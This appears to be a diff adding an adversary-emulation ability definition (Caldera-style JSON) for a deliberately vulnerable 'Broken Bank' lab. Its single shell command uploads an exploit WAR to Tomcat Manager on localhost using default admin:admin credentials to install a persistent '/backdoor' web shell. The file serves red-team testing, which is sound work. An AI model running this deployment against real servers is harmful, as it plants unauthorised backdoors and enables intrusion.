@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "d688e4ec-c0b2-4782-bcac-44ee1f0a92e4",
+    "tactic":  "persistence",
+    "technique_name":  "Server Software Component: Web Shell",
+    "technique_id":  "T1505.003",
+    "name":  "BB-WARDeploy",
+    "description":  "Deploy backdoor WAR to Tomcat Manager using default admin:admin credentials for persistent webshell [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "docker cp gocortex-broken-bank:/app/exploit-app/target/exploit-app.war /tmp/exploit-app.war 2\u003e/dev/null \u0026\u0026 curl -s -u admin:admin \"http://localhost:9999/manager/text/deploy?path=/backdoor\" -T /tmp/exploit-app.war",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "persistence"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
